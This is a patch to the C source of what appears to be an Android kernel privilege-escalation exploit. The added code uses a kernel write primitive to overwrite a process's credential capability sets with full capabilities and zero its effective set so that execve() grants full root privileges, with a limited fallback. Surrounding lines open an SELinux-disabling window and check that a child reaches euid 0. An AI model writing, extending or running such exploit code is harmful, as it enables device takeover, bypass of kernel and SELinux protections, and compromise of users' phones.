@@ -324,6 +324,26 @@ static int mode_run(void)
     (void)patch_cred(cred, g_spray);
 
     /*
+     * Capability endgame.
+     *
+     * The fixed 8-byte word can only produce 0x000e000500c0, which lacks
+     * CAP_SYS_ADMIN (setns, kptr_restrict) and CAP_DAC_OVERRIDE
+     * (/data/local/tmp 0771).  patch_caps_limited() is therefore only the
+     * fallback.  The EV_PWR chain overwrites cap_bset with 0x01ffffffffff;
+     * the zero store at cap_effective (0x38..0x3f) removes the two high
+     * bytes the unaligned bset store leaves in effective, so the next
+     * execve() rebuilds permitted/effective exactly from the full bset.
+     */
+    (void)patch_caps_limited(cred, g_spray);
+    if (chain_set_bset(cred, g_slide, g_spray) == 0) {
+        (void)write_store_retry(cred + CRED_CAP_EFFECTIVE, 1, g_spray,
+                                "cap.eff.zero");
+        wlog("[+] chain: full cap_bset staged; effective cleared\n");
+    } else {
+        wlog("[!] chain: full cap_bset failed; limited-cap fallback\n");
+    }
+
+    /*
      * Split responsibilities: this process holds the write primitive, so it
      * owns the SELinux window; the child holds the patched cred, so it runs
      * the manager's ksud.  Order: open window -> wake child -> wait -> close.
@@ -409,6 +429,12 @@ static int mode_run(void)
                          rep.uid);
                 if (rep.euid != 0)
                     wlog("[!] child did not reach euid 0\n");
+                /*
+                 * Capabilities are not read here.  /proc/pid/status reads
+                 * CapBnd from real_cred, which can differ from the cred
+                 * object patched here.  The script re-reads its own status
+                 * after execve() and chooses the full-cap vs fallback path.
+                 */
             } else {
                 wlog("[!] child report missing (got=%zd/%zu)\n", got, sizeof(rep));
             }
